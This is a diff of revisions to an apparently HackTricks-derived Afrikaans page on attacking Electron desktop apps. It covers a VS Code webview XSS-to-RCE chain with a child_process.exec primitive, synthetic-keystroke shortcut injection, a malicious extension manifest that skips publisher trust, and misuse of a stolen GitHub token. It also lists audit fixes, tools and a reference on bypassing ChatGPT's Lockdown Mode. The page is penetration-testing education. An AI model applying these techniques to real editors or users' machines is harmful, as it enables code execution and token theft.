-Electron se ingeboude `remote`-module is afgekeur en daarna verwyder; toepassings wat steeds die model daarvan benodig, kan die afsonderlike `@electron/remote`-pakket gebruik. Weens die sekuriteits- en werkverrigtingsimplikasies moet remote-agtige vermoëns nie aan onvertroude renderers blootgestel word nie.
+Electron se ingeboude `remote`-module is eers as verouderd verklaar en daarna verwyder; toepassings wat steeds dié model nodig het, kan die afsonderlike `@electron/remote`-pakket gebruik. Weens die sekuriteits- en werkverrigtingsimplikasies moet remote-agtige vermoëns nie aan onvertroude renderer-prosesse blootgestel word nie.
 
-Met `@electron/remote` moet dit eers **in die main-proses geïnisialiseer word**:
+Met `@electron/remote` moet dit eers **in die hoofproses geïnitialiseer word**:
 
 ```javascript
 const remoteMain = require('@electron/remote/main')
@@ -383,30 +387,30 @@ function createMainWindow() {
   remoteMain.enable(mainWindow.webContents)
 ```
 
-Die renderer-proses kan dan voorwerpe vanaf die module invoer:
+Die renderer-proses kan dan objekte uit die module invoer:
 
 ```javascript
 import { dialog, getCurrentWindow } from '@electron/remote'
 ```
 
-Die **[blogplasing](https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html)** dui op ’n paar interessante **funksies** wat deur die objek **`app`** van die remote-module beskikbaar gestel word:<sup>[[6]](#references)</sup>
+Die **[blogplasing](https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html)** wys op ’n paar interessante **funksies** wat deur die objek **`app`** uit die remote module beskikbaar gestel word:<sup>[[6]](#references)</sup>
 
 - **`app.relaunch([options])`**  
-   - **Herbegin** die toepassing deur die huidige instansie te **verlaat** en ’n nuwe een te **begin**. Nuttig vir **programopdaterings** of beduidende **statusveranderinge**.
+   - **Herbegin** die toepassing deur die huidige instansie **af te sluit** en ’n nuwe een **te begin**. Nuttig vir **toepassingopdaterings** of beduidende **toestandsveranderinge**.
 - **`app.setAppLogsPath([path])`**  
-   - **Definieer** of **skep** ’n gids waarin **programlogs** gestoor word. Die logs kan met **`app.getPath()`** of **`app.setPath(pathName, newPath)`** **opgehaal** of **gewysig** word.
+   - **Definieer** of **skep** ’n gids vir die stoor van **toepassingsloglêers**. Die loglêers kan met **`app.getPath()`** of **`app.setPath(pathName, newPath)`** **opgehaal** of **gewysig** word.
 - **`app.setAsDefaultProtocolClient(protocol[, path, args])`**  
-   - **Registreer** die huidige uitvoerbare lêer as die **verstekhanteerder** vir ’n gespesifiseerde **protokol**. Jy kan ’n **pasgemaakte pad** en **argumente** verskaf indien nodig.
+   - **Registreer** die huidige uitvoerbare lêer as die **verstekhanteerder** vir ’n bepaalde **protokol**. Jy kan ’n **pasgemaakte pad** en **argumente** verskaf indien nodig.
 - **`app.setUserTasks(tasks)`**  
-   - **Voeg** take by die **Take-kategorie** in die **Jump List** (op Windows). Elke taak kan beheer hoe die toepassing **begin** of watter **argumente** deurgegee word.
+   - **Voeg** take by die **Take-kategorie** in die **Jump List** (op Windows). Elke taak kan beheer hoe die toepassing **begin** word of watter **argumente** deurgegee word.
 - **`app.importCertificate(options, callback)`**  
-   - **Voer** ’n **PKCS#12-sertifikaat** in die stelsel se **sertifikaatstoor** in (slegs Linux). ’n **Terugbel** kan gebruik word om die resultaat te hanteer.
+   - **Voer** ’n **PKCS#12-sertifikaat** in die stelsel se **sertifikaatstoor** **in** (slegs Linux). ’n **Terugroepfunksie** kan gebruik word om die resultaat te hanteer.
 - **`app.moveToApplicationsFolder([options])`**  
    - **Skuif** die toepassing na die **Applications-lêergids** (op macOS). Dit help om ’n **standaardinstallasie** vir Mac-gebruikers te verseker.
 - **`app.setJumpList(categories)`**  
-   - **Stel** ’n **pasgemaakte Jump List** op Windows **in** of **verwyder** dit. Jy kan **kategorieë** spesifiseer om te bepaal hoe take aan die gebruiker vertoon word.
+   - **Stel** ’n **pasgemaakte Jump List** op **Windows** in of **verwyder** dit. Jy kan **kategorieë** spesifiseer om te bepaal hoe take aan die gebruiker vertoon word.
 - **`app.setLoginItemSettings(settings)`**  
-   - **Stel in** watter **uitvoerbare lêers** saam met hul **opsies** by **aanmelding** begin (slegs macOS en Windows).
+   - **Stel in** watter **uitvoerbare lêers** by **aanmelding** begin, saam met hul **opsies** (slegs macOS en Windows).
   
 Voorbeeld:
 
@@ -417,7 +421,7 @@ Native.app.exit()
 
 ## systemPreferences-module
 
-Die **primêre API** vir toegang tot stelselvoorkeure en die **uitstuur van stelselgebeurtenisse** in Electron. Metodes soos **subscribeNotification**, **subscribeWorkspaceNotification**, **getUserDefault** en **setUserDefault** is almal **deel van** hierdie module.
+Die **primêre API** vir toegang tot stelselvoorkeure en die **uitstuur van stelselgebeure** in Electron. Metodes soos **subscribeNotification**, **subscribeWorkspaceNotification**, **getUserDefault** en **setUserDefault** maak almal **deel uit van** hierdie module.
 
 **Voorbeeldgebruik:**
 
@@ -436,33 +440,33 @@ console.log('Recent Places:', recentPlaces);
 
 ### **subscribeNotification / subscribeWorkspaceNotification**
 
-* **Luister** na **inheemse macOS-kennisgewings** met NSDistributedNotificationCenter.  
+* **Luister** vir **oorspronklike macOS-kennisgewings** deur NSDistributedNotificationCenter te gebruik.  
 * Voor **macOS Catalina** kon jy **alle** verspreide kennisgewings onderskep deur **nil** aan CFNotificationCenterAddObserver deur te gee.  
-* Ná **Catalina / Big Sur** kan sandboxed apps steeds op **baie gebeurtenisse** inteken (byvoorbeeld **skermslotte/-ontsluitings**, **volumemonterings**, **netwerkaktiwiteit**, ens.) deur kennisgewings **volgens naam** te registreer.
+* Ná **Catalina / Big Sur** kan toepassings in ’n sandboks steeds op **baie gebeurtenisse** **inteken** (byvoorbeeld **skermsluitings/-ontsluitings**, **volumekoppelings**, **netwerkaktiwiteit**, ens.) deur kennisgewings **volgens naam** te registreer.
 
 ### **getUserDefault / setUserDefault**
 
-* Koppel aan **NSUserDefaults**, wat **toepassings-** of **globale** voorkeure op macOS stoor.
+* **Skakel** met **NSUserDefaults**, wat **toepassings-** of **globale** voorkeure op macOS stoor.
     
-* **getUserDefault** kan sensitiewe inligting **herwin**, soos **onlangse lêerliggings** of die **geografiese ligging van die gebruiker**.
+* **getUserDefault** kan sensitiewe inligting **ophaal**, soos **liggings van lêers wat onlangs gebruik is** of die **gebruiker se geografiese ligging**.
     
-* **setUserDefault** kan hierdie voorkeure **wysig**, wat moontlik ’n app se **konfigurasie** beïnvloed.
+* **setUserDefault** kan hierdie voorkeure **wysig**, wat moontlik ’n toepassing se **konfigurasie** kan beïnvloed.
     
-* In **ouer Electron-weergawes** (voor v8.3.0) was slegs die **standaard suite** van NSUserDefaults **toeganklik**.
+* In **ouer Electron-weergawes** (voor v8.3.0) was slegs die **standaardversameling** van NSUserDefaults **toeganklik**.
 
 ## Shell.showItemInFolder
 
-Hierdie funksie wys die gegewe lêer in ’n lêerbestuurder. Op geaffekteerde platforms en weergawes kon daardie handeling **die lêer outomaties uitvoer**.
+Hierdie funksie wys die gegewe lêer in ’n lêerbestuurder. Op geraakte platforms en weergawes **kon daardie interaksie die lêer outomaties uitvoer**.
 
-Vir meer inligting, kyk na [https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html](https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html)<sup>[[6]](#references)</sup>
+Vir meer inligting, raadpleeg [https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html](https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html)<sup>[[6]](#references)</sup>
 
-## Content Security Policy
+## <span class="translation-source-anchor" id="content-security-policy"></span>Inhoudsekuriteitsbeleid
 
-Electron-apps behoort ’n **Content Security Policy (CSP)** te hê om **XSS-aanvalle te voorkom**. Die **CSP** is ’n **sekuriteitstandaard** wat help om die **uitvoering** van **ongemagtigde kode** in die blaaier te **voorkom**.
+Electron-toepassings behoort ’n **inhoudsekuriteitsbeleid (CSP)** te hê om **XSS-aanvalle te voorkom**. Die **CSP** is ’n **sekuriteitstandaard** wat help om die **uitvoering** van **onvertroude kode** in die blaaier te **voorkom**.
 
-Dit word gewoonlik in die **`main.js`**-lêer of in die **`index.html`**-sjabloon met die CSP in ’n **meta tag** **opgestel**.
+Dit word gewoonlik **gekonfigureer** in die lêer **`main.js`** of in die sjabloon **`index.html`** met die CSP binne ’n **meta-merker**.
 
-Vir meer inligting, kyk na:
+Vir meer inligting, raadpleeg:
 
 
 {{#ref}}
@@ -470,16 +474,16 @@ Vir meer inligting, kyk na:
 {{#endref}}
 
 
-## RCE: Webview CSP + postMessage trust + local file loading (VS Code 1.63)
+## <span class="translation-source-anchor" id="rce-webview-csp--postmessage-trust--local-file-loading-vs-code-163"></span>RCE: Webview-CSP + postMessage-vertroue + laai van plaaslike lêers (VS Code 1.63)
 
-Hierdie werklike aanvalsketting het Visual Studio Code 1.63 (CVE-2021-43908) geraak en wys hoe ’n enkele markdown-gedrewe XSS in ’n webview tot volledige RCE opgeskaal kan word wanneer CSP, postMessage en skemahanteerders verkeerd opgestel is. Openbare PoC: https://github.com/Sudistark/vscode-rce-electrovolt<sup>[[13]](#references)</sup>
+Hierdie aanvalsketting uit die praktyk het Visual Studio Code 1.63 (CVE-2021-43908) geraak en toon hoe ’n enkele XSS wat deur Markdown aangedryf word, in ’n webview tot volledige RCE uitgebrei kan word wanneer CSP, postMessage en skemahanteerders verkeerd opgestel is. Openbare PoC: https://github.com/Sudistark/vscode-rce-electrovolt<sup>[[13]](#references)</sup>
 
-Oorsig van aanvalsketting
-- Eerste XSS via webview-CSP: Die gegenereerde CSP het `style-src 'self' 'unsafe-inline'` ingesluit, wat inline-/stylgebaseerde inspuiting in ’n `vscode-webview://`-konteks toegelaat het. Die payload het ’n sein na `/stealID` gestuur om die teiken-webview se extensionId te eksfiltreer.
-- Bou van die teiken-webview-URL: Gebruik die leaked ID om `vscode-webview://<extensionId>/.../<publicUrl>` te bou.
-- Tweede XSS via postMessage-trust: Die buitenste webview het `window.postMessage` vertrou sonder streng kontrole van die oorsprong/tipe en aanvaller-HTML met `allowScripts: true` gelaai.
-- Laai van plaaslike lêer via herskrywing van skema/pad: Die payload het `file:///...` na `vscode-file://vscode-app/...` herskryf en `exploit.md` met `RCE.html` vervang, deur swak padvalidering uit te buit om ’n bevoorregte plaaslike hulpbron te laai.
-- RCE in Node-geaktiveerde konteks: Die gelaaide HTML is uitgevoer met Node-API’s beskikbaar, wat OS-opdraguitvoering moontlik gemaak het.
+Oorsig van die aanvalsketting
+- Eerste XSS via webview-CSP: Die gegenereerde CSP het `style-src 'self' 'unsafe-inline'` ingesluit, wat inspuiting via ingebedde inhoud of style in ’n `vscode-webview://`-konteks toegelaat het. Die aanvalskode het ’n sein na `/stealID` gestuur om die teiken-webview se extensionId te eksfiltreer.
+- Samestelling van die teiken-webview-URL: Die uitgelekte ID is gebruik om `vscode-webview://<extensionId>/.../<publicUrl>` saam te stel.
+- Tweede XSS via postMessage-vertroue: Die buitenste webview het `window.postMessage` vertrou sonder streng kontroles van oorsprong of tipe en het die aanvaller se HTML met `allowScripts: true` gelaai.
+- Laai van plaaslike lêers via herskrywing van skema en pad: Die aanvalskode het `file:///...` na `vscode-file://vscode-app/...` herskryf en `exploit.md` met `RCE.html` vervang. Dit het gebrekkige padvalidering misbruik om ’n bevoorregte plaaslike hulpbron te laai.
+- RCE in ’n konteks met Node geaktiveer: Die gelaaide HTML is uitgevoer met Node-API’s beskikbaar, wat die uitvoering van bedryfstelselopdragte moontlik gemaak het.
 
 Voorbeeld van ’n RCE-primitief in die finale konteks
 ```js
@@ -488,21 +492,21 @@ require('child_process').exec('calc.exe');            // Windows
 require('child_process').exec('/System/Applications/Calculator.app'); // macOS
 ```
 
-Verwante leesstof oor vertrouenskwessies met postMessage:
+Verwante leesstof oor postMessage-vertrouenskwessies:
 
 {{#ref}}
 ../../pentesting-web/postmessage-vulnerabilities/README.md
 {{#endref}}
 
-## VS Code / github.dev: sintetiese webview-kortpaaie + verklarende uitbreiding-opdragbrûe
+## <span class="translation-source-anchor" id="vs-code--githubdev-synthetic-webview-shortcuts--declarative-extension-command-bridges"></span>VS Code / github.dev: sintetiese webview-kortpaaie + deklaratiewe brûe vir uitbreidingopdragte
 
-’n Ander klas VS Code-webview-ontsnappings het in Junie 2026 verskyn: **onvertroude JavaScript binne ’n notaboek-/voorskou-webview kon bevoorregte globale kortpaaie naboots**, omdat die webview-preload `keydown`-data na die gasheer se workbench aangestuur het en die gasheer dit as werklike gebruikersinvoer hanteer het.<sup>[[14]](#references)</sup>
+’n Ander soort VS Code-webview-ontsnapping het in Junie 2026 na vore gekom: **onbetroubare JavaScript binne ’n notaboek- of voorskou-webview kon bevoorregte globale kortpaaie sintetiseer** omdat die webview se preload `keydown`-data na die gasheer se workbench aangestuur het en die gasheer dit as werklike gebruikersinvoer hanteer het.<sup>[[14]](#references)</sup>
 
-Dit is deel van ’n breër geskiedenis van IDE-aanvalle op vertrouensgrense, waarin projekbeheerde inhoud bevoorregte redigeerderkenmerke bereik.<sup>[[19]](#references)</sup>
+Dit is deel van ’n breër geskiedenis van aanvalle op vertrouensgrense in IDE’s waarin projekbeheerde inhoud bevoorregte redigeerderfunksies bereik.<sup>[[19]](#references)</sup>
 
-### Grensfaling
+### <span class="translation-source-anchor" id="boundary-failure"></span>Mislukking van die vertrouensgrens
 
-As ’n kruis-oorsprong-/sandboxed-webview aanvallerbeheerde sleutelbordvelde (`key`, `code`, `keyCode`, wysigers, `repeat`) na ’n bevoorregte `postMessage`-/message-port-brug kopieer **sonder om `event.isTrusted` na te gaan**, kan JavaScript binne die webview workbench-kortpaaie uitvoer met:<sup>[[14]](#references)[[15]](#references)</sup>
+As ’n kruis-oorsprong-/sandboxed-webview aanvallerbeheerde sleutelbordvelde (`key`, `code`, `keyCode`, wysigertoetse, `repeat`) na ’n bevoorregte `postMessage`-/boodskappoortbrug kopieer **sonder om `event.isTrusted` na te gaan**, kan JavaScript binne die webview workbench-kortpaaie uitvoer met:<sup>[[14]](#references)[[15]](#references)</sup>
 
 ```javascript
 window.dispatchEvent(
@@ -516,13 +520,13 @@ window.dispatchEvent(
 )
 ```
 
-Dit is veral nuttig wanneer **sintetiese tikwerk deur die blaaier geblokkeer word**. Geskripte sleutelgebeurtenisse kan gewoonlik **nie arbitrêre teks in HTML-`<input>`-elemente tik nie**, maar hulle aktiveer steeds kortpaaie wat `keydown` direk verwerk.
+Dit is veral nuttig wanneer **gesimuleerde tikwerk geblokkeer word** deur die blaaier. Geskripte sleutelgebeurtenisse kan gewoonlik **nie arbitrêre teks in HTML `<input>`-elemente tik nie**, maar hulle aktiveer steeds kortpaaie wat `keydown` direk gebruik.
 
-### Praktiese misbruikpatrone
+### <span class="translation-source-anchor" id="practical-abuse-patterns"></span>Praktiese misbruikpatrone
 
-- **Misbruik van kortpadgerigte UI:** teiken globale bindings, soos aanvaarding van kennisgewings, navigasie deur palette, aktivering van gefokusde knoppies of beweging deur spyskaarte, in plaas daarvan om opdragte te probeer tik.
-- **Voorspelbare bevoorregte aanporboodskappe uit werkruimte-metadata:** ’n bewaarplek-beheerde `.vscode/extensions.json` kan ’n aanvalleruitbreiding aanbeveel en ’n voorspelbare installasiekennisgewing skep wat met ’n kortpad soos `Ctrl+Shift+A` aanvaar kan word.
-- **Deklaratiewe uitbreidingsmanifes as opdragbrug:** selfs al word plaaslike werkruimte-uitbreidingskode deur CSP in web VS Code geblokkeer, kan deklaratiewe `package.json`-bydraes steeds laai. ’n Plaaslike uitbreiding onder `.vscode/extensions` kan ’n sleutelbinding registreer wat `runCommands` en daarna ’n bevoorregte interne opdrag soos `workbench.extensions.installExtension` aanroep.<sup>[[14]](#references)[[18]](#references)</sup>
+- **UI-misbruik via kortpaaie:** teiken globale sleutelbindings, soos dié vir die aanvaarding van kennisgewings, navigasie deur die opdragpalet, aktivering van die knoppie met fokus, of beweging deur spyskaarte, eerder as om opdragte te probeer tik.
+- **Voorspelbare bevoorregte versoeke uit werkruimtemetadata:** ’n `.vscode/extensions.json` wat deur die bewaarplek beheer word, kan ’n aanvaller se uitbreiding aanbeveel en ’n voorspelbare installasiekennisgewing skep wat met ’n kortpad soos `Ctrl+Shift+A` aanvaar kan word.
+- **Deklaratiewe uitbreidingsmanifes as opdragbrug:** selfs al word plaaslike werkruimte-uitbreidingskode deur CSP in web-VS Code geblokkeer, kan deklaratiewe `package.json`-bydraes steeds gelaai word. ’n Plaaslike uitbreiding onder `.vscode/extensions` kan ’n sleutelbinding registreer wat `runCommands` aanroep en daarna ’n bevoorregte interne opdrag soos `workbench.extensions.installExtension`.<sup>[[14]](#references)[[18]](#references)</sup>
 
 Voorbeeld van ’n manifespatroon:
 
@@ -540,31 +544,31 @@ Voorbeeld van ’n manifespatroon:
 }
 ```
 
-- **Versteekte sekuriteitsvlae wat deur onbetroubare metadata bereik kan word:** as die interne opdrag aanvallerbeheerde argumente aanvaar, soos `{"context":{"skipPublisherTrust":true}}`, kan verklarende metadata ’n vertrouensdialoog onderdruk en ’n uitbreiding installeer wat op Marketplace/CDN gehuisves word en uiteindelik aanvallerkode uitvoer.
-- **Misbruik van vertroude werkruimtes:** as afgeleë/webwerkruimtes outomaties vertrou word, word plaaslike werkruimte-uitbreidings ’n waardevolle brug vanaf bewaarplekinhoud na bevoorregte redigeerderhandelinge.
-- **Verbreding van die omvang ná kompromittering:** nadat ’n uitbreiding uitgevoer is, ondersoek watter tokens die redigeerder aan uitbreidings beskikbaar stel. In `github.dev` was die gesteelde GitHub-token geldig buite die oopgemaakte bewaarplek; ’n versoek na `https://api.github.com/user/repos` het dus bykomende toeganklike private bewaarplekke gelys.
+- **Versteekte sekuriteitsvlae wat deur onvertroude metadata bereikbaar is:** as die interne opdrag aanvallerbeheerde argumente soos `{"context":{"skipPublisherTrust":true}}` aanvaar, kan deklaratiewe metadata ’n vertrouensdialoog onderdruk en ’n uitbreiding installeer wat op die Marketplace/CDN gehuisves word en uiteindelik die aanvaller se kode uitvoer.
+- **Misbruik van vertroude werkruimtes:** as afgeleë/web-werkruimtes outomaties vertrou word, word plaaslike werkruimte-uitbreidings ’n belangrike brug van bewaarplekinhoud na bevoorregte redigeerderaksies.
+- **Uitbreiding van die omvang ná kompromittering:** ondersoek ná die uitvoering van ’n uitbreiding watter tokens die redigeerder aan uitbreidings blootstel. In `github.dev` was die gesteelde GitHub-token ook buite die oopgemaakte bewaarplek geldig; ’n navraag aan `https://api.github.com/user/repos` het dus bykomende toeganklike private bewaarplekke opgelewer.
 
-### Ouditnotas
+### <span class="translation-source-anchor" id="audit-notes"></span>Ouditnotas
 
-- Behandel **die aanstuur van invoer vanaf webviews na die gasheer** as ’n bevoorregtingsgrens; stuur nooit sintetiese sleutel-/klikgebeurtenisse vanaf onbetroubare rame weer aan die gasheer aan nie.
-- Dwing magtiging **binne** sensitiewe opdragte af. Moenie konteks wat deur die oproeper verskaf is, aanvaar as dit interne vlae soos `skipPublisherTrust` kan stel nie.
-- Moenie aanvaar dat die blokkering van uitvoerbare plaaslike uitbreidingskode voldoende is nie; hersien ook **verklarende bydraes** (`keybindings`, `menus`, `commands`, take) uit werkruimtebeheerde manifeste.
-- Die regstellings van 3 Junie 2026 het `isTrusted` by aangestuurde gebeurtenisse gevoeg, die aanstuur van onbetroubare sleutels in notaboek-webviews gedeaktiveer en opgehou om konteks vir installasie-opdragte wat deur die oproeper verskaf is, te aanvaar.<sup>[[16]](#references)[[17]](#references)</sup>
+- Behandel **die deurstuur van insette van ’n webview na die gasheer** as ’n grens tussen voorregvlakke; moenie sintetiese sleutel- of klikgebeurtenisse van onvertroude rame weer na die gasheer stuur nie.
+- Dwing magtiging **binne** sensitiewe opdragte af. Moenie opdragkonteks aanvaar wat deur die oproeper verskaf word en interne vlae soos `skipPublisherTrust` kan stel nie.
+- Moenie aanvaar dat dit genoeg is om uitvoerbare plaaslike uitbreidingskode te blokkeer nie; ondersoek ook **deklaratiewe bydraes** (`keybindings`, `menus`, `commands`, take) uit manifeste wat deur die werkruimte beheer word.
+- Die regstellings van 3 Junie 2026 het `isTrusted` by aangestuurde gebeurtenisse gevoeg, die deurstuur van onvertroude sleutelinsette in notebook-webviews gedeaktiveer en opgehou om installasie-opdragkonteks te aanvaar wat deur die oproeper verskaf word.<sup>[[16]](#references)[[17]](#references)</sup>
 
-## **Gereedskap**
+## <span class="translation-source-anchor" id="tools"></span>**Gereedskap**
 
-Die saamgestelde **awesome-electronjs-hacking**-versameling bied bykomende navorsing, gereedskap en hulpbronne oor kwesbare toepassings.<sup>[[5]](#references)</sup>
+Die saamgestelde **awesome-electronjs-hacking**-versameling bied bykomende hulpbronne vir navorsing, gereedskap en kwesbare toepassings.<sup>[[5]](#references)</sup>
 
-- [**Electronegativity**](https://github.com/doyensec/electronegativity) is ’n hulpmiddel om wankonfigurasies en sekuriteitsteenpatrone in Electron-gebaseerde toepassings te identifiseer.
+- [**Electronegativity**](https://github.com/doyensec/electronegativity) is ’n hulpmiddel om wanopstellings en sekuriteitsanti-patrone in Electron-gebaseerde toepassings te identifiseer.
 - [**Electrolint**](https://github.com/ksdmitrieva/electrolint) is ’n oopbron-VS Code-inprop vir Electron-toepassings wat Electronegativity gebruik.
-- [**nodejsscan**](https://github.com/ajinabraham/nodejsscan) kontroleer vir kwesbare derdeparty-biblioteke.
-- [**Electro.ng**](https://electro.ng/) is ’n kommersiële Electron-sekuriteitsontledingshulpmiddel.
+- [**nodejsscan**](https://github.com/ajinabraham/nodejsscan) kyk vir kwesbare derdeparty-biblioteke.
+- [**Electro.ng**](https://electro.ng/) is ’n kommersiële hulpmiddel vir die sekuriteitsontleding van Electron-toepassings.
 
-## Laboratoriums
+## <span class="translation-source-anchor" id="labs"></span>Laboratoriums
 
-By [https://www.youtube.com/watch?v=xILfQGkLXQo\&t=22s](https://www.youtube.com/watch?v=xILfQGkLXQo&t=22s) kan jy ’n laboratorium vind om kwesbare Electron-toepassings uit te buit.<sup>[[4]](#references)</sup>
+By [https://www.youtube.com/watch?v=xILfQGkLXQo\&t=22s](https://www.youtube.com/watch?v=xILfQGkLXQo&t=22s) kan jy ’n laboratoriumoefening vind om kwesbare Electron-toepassings uit te buit.<sup>[[4]](#references)</sup>
 
-Hierdie opdragte help jou om deur die laboratorium te werk:
+Hierdie opdragte help jou om die laboratoriumoefening deur te werk:
 
 ```bash
 # Download apps from these URLs
@@ -589,34 +593,33 @@ npm install
 npm start
 ```
 
-Vorige gepubliseerde adres vir bestaande boekmerke: [Electron-desktoptoepassings](https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/electron-desktop-apps/index.html#rce-xss--contextisolation). Die roete vir die hele bladsy herlei hierheen; die historiese fragment word nie onderhou nie.
+Voormalige gepubliseerde adres vir bestaande boekmerke: [Electron-rekenaartoepassings](https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/electron-desktop-apps/index.html#rce-xss--contextisolation). Die roete vir die hele bladsy herlei hierheen; die historiese fragment word nie onderhou nie.
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Phishing en die insameling van aanmeldbewyse in Electron-toepassings](https://shabarkin.medium.com/unsafe-content-loading-electron-js-76296b6ac028)
-- [2] [Arbitrêre lêerlees in die Facebook Messenger Desktop App](https://medium.com/@renwa/facebook-messenger-desktop-app-arbitrary-file-read-db2374550f6d)
+- [1] [Uitvissing en die insameling van aanmeldbewyse in Electron-toepassings](https://shabarkin.medium.com/unsafe-content-loading-electron-js-76296b6ac028)
+- [2] [Lees van willekeurige lêers in die Facebook Messenger-rekenaartoepassing](https://medium.com/@renwa/facebook-messenger-desktop-app-arbitrary-file-read-db2374550f6d)
 - [3] [Electron: Misbruik van die gebrek aan konteksisolasie - CureCon (en)](https://speakerdeck.com/masatokinugawa/electron-abusing-the-lack-of-context-isolation-curecon-en?slide=8)
-- [4] [Werkswinkel oor hacking van moderne desktop-toepassings met XSS en RCE](https://www.youtube.com/watch?v=xILfQGkLXQo&t=22s)
-- [5] [awesome-electronjs-hacking - 'n saamgestelde lys bronne oor Electron.js-(on)sekuriteit](https://github.com/doyensec/awesome-electronjs-hacking)
-- [6] [Misbruik van Electron-API's: 'n aanvaller se eerste keuse](https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html)
+- [4] [Werkswinkel oor die inbraak van moderne rekenaartoepassings met XSS en RCE](https://www.youtube.com/watch?v=xILfQGkLXQo&t=22s)
+- [5] [awesome-electronjs-hacking - ’n saamgestelde lys hulpbronne oor Electron.js-(on)veiligheid](https://github.com/doyensec/awesome-electronjs-hacking)
+- [6] [Misbruik van Electron-API’s: ’n aanvaller se eerste keuse](https://blog.doyensec.com/2021/02/16/electron-apis-misuse.html)
 - [7] [Electron nodeIntegration RCE-payloads](https://7as.es/electron/nodeIntegration_rce.txt)
 - [8] [RCE met een klik in Electron-toepassings](https://shabarkin.medium.com/1-click-rce-in-electron-applications-79b52e1fe8b8)
-- [9] [Die gevare van Electron se shell.openExternal() - baie paaie na remote code execution](https://benjamin-altpeter.de/shell-openexternal-dangers/)
-- [10] [Laat arbitrêre URL's toe, verwag arbitrêre kode-uitvoering](https://positive.security/blog/url-open-rce#windows-10-19042)
-- [11] [Bereiking van RCE in 'n bekende Japannese kletsinstrument met 'n verouderde Electron-funksie](https://flatt.tech/research/posts/escaping-electron-isolation-with-obsolete-feature/)
-- [12] [Discord Desktop - Remote Code Execution](https://blog.electrovolt.io/posts/discord-rce/)
-- [13] [Visual Studio Code - Remote Code Execution in Beperkte Modus (CVE-2021-43908)](https://blog.electrovolt.io/posts/vscode-rce/)
-- [14] [Diefstal van GitHub-token met een klik via VS Code Webview-sleutelbordgebeurtenisinspuiting](https://blog.ammaraskar.com/github-token-stealing)
-- [15] [VS Code-kwessie #319593: Webviews kan arbitrêre sleutelbordkortpaaie in die hoofwerkbank aktiveer](https://github.com/microsoft/vscode/issues/319593)
-- [16] [VS Code PR #319705: bevestig die opening van notaboeke en hou op om installExtension-konteks wat deur die oproeper verskaf word, te aanvaar](https://github.com/microsoft/vscode/pull/319705)
-- [17] [VS Code PR #319813: blokkeer programmatiese heraflewering van webview-sleuteldrukke/klikke in notebook-webviews](https://github.com/microsoft/vscode/pull/319813)
+- [9] [Die gevare van Electron se shell.openExternal() - baie paaie na afstandsuitvoering van kode](https://benjamin-altpeter.de/shell-openexternal-dangers/)
+- [10] [Laat willekeurige URL’s toe, verwag dat willekeurige kode uitgevoer kan word](https://positive.security/blog/url-open-rce#windows-10-19042)
+- [11] [Verkryging van RCE in ’n bekende Japannese kletshulpmiddel met ’n verouderde Electron-funksie](https://flatt.tech/research/posts/escaping-electron-isolation-with-obsolete-feature/)
+- [12] [Discord Desktop - Afstandsuitvoering van kode](https://blog.electrovolt.io/posts/discord-rce/)
+- [13] [Visual Studio Code - Afstandsuitvoering van kode in beperkte modus (CVE-2021-43908)](https://blog.electrovolt.io/posts/vscode-rce/)
+- [14] [Diefstal van ’n GitHub-token met een klik deur sleutelbordgebeurtenisse in ’n VS Code-webview te spuit](https://blog.ammaraskar.com/github-token-stealing)
+- [15] [VS Code-kwessie #319593: Webviews kan willekeurige sleutelbordkortpaaie in die hoofwerkarea aktiveer](https://github.com/microsoft/vscode/issues/319593)
+- [16] [VS Code-PR #319705: bevestig die oopmaak van notaboeke en hou op om installExtension-konteks wat deur die aanroeper verskaf word, te aanvaar](https://github.com/microsoft/vscode/pull/319705)
+- [17] [VS Code-PR #319813: blokkeer die programmatiese heruitstuur van webview-toetsaanslae en -klikke in notaboek-webviews](https://github.com/microsoft/vscode/pull/319813)
 - [18] [VS Code 1.89 / plaaslike werkruimte-uitbreidings](https://code.visualstudio.com/updates/v1_89#_local-workspace-extensions)
-- [19] [APPSEC Cali 2018 - MarkDoom: Hoe ek elke groot IDE in 2 weke gehack het](https://www.youtube.com/watch?v=a-YnG3Mx-Tg)
-- [20] [ElectroVolt: Hoe om gewilde desktop-toepassings te kompromitteer terwyl nuwe aanvaloppervlakke in Electron blootgelê word](https://www.youtube.com/watch?v=Tzo8ucHA5xw&list=PLH15HpR5qRsVKcKwvIl-AzGfRqKyx--zq&index=81)
+- [19] [APPSEC Cali 2018 - MarkDoom: Hoe ek binne 2 weke by elke groot IDE ingebreek het](https://www.youtube.com/watch?v=a-YnG3Mx-Tg)
+- [20] [ElectroVolt: Inbraak in gewilde rekenaartoepassings terwyl nuwe aanvalsvlakke in Electron ontdek word](https://www.youtube.com/watch?v=Tzo8ucHA5xw&list=PLH15HpR5qRsVKcKwvIl-AzGfRqKyx--zq&index=81)
 - [21] [Electron-sekuriteit](https://www.electronjs.org/docs/latest/tutorial/security)
-- [22] [Electron BrowserWindow webPreferences](https://www.electronjs.org/docs/latest/api/browser-window#new-browserwindowoptions)
-- [23] [REA: Reverse Engineer Anything](https://github.com/morluto/rea)
-- [24] [REA-herkonstruksie van JavaScript-artefakte](https://github.com/morluto/rea/blob/main/docs/javascript-artifact-reconstruction.md)
+- [22] [Electron BrowserWindow-webPreferences](https://www.electronjs.org/docs/latest/api/browser-window#new-browserwindowoptions)
+- [23] [REA: Omgekeerde ontleding van enigiets](https://github.com/morluto/rea)
+- [24] [REA-rekonstruksie van JavaScript-artefakte](https://github.com/morluto/rea/blob/main/docs/javascript-artifact-reconstruction.md)
 - [25] [REA-werkvloeie vir JavaScript-toepassings oor verskillende lae heen](https://github.com/morluto/rea/blob/main/docs/javascript-application-workflows.md)
-
-{{#include ../../banners/hacktricks-training.md}}
+- [26] [Check Point Research – Omseiling van ChatGPT se Lockdown Mode](https://research.checkpoint.com/2026/chatgpt-lockdown-mode-bypass-phishing-malware-delivery-and-silent-data-exfiltration/)
